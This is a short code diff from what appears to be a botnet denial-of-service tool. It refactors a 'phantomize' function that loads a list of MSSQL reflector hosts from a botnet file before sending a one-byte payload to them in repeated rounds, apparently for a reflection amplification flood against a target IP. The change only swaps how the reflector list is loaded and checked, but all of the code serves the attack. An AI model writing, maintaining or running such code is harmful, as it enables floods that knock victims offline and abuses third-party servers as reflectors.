@@ -26,13 +26,9 @@ mssql_file = "botnet/mssql.txt"
 def phantomize(ip, rounds):
     n=0
     try:
-        from core._botnet import load_botnet_file, warn_placeholders
-        reflectors, _empty, _all_placeholder = load_botnet_file(mssql_file)
-        if _empty:
-            print("[Error] [AI] [PHANTOM] botnet/mssql.txt is empty -> [Aborting!]")
-            return
-        if _all_placeholder:
-            warn_placeholders("PHANTOM", mssql_file, kind="mssql")
+        from core._botnet import roster_for
+        reflectors, _usable = roster_for("PHANTOM", mssql_file, kind="mssql")
+        if not _usable:
             return
         payload = b'\x02'
         for x in range(int(rounds)):
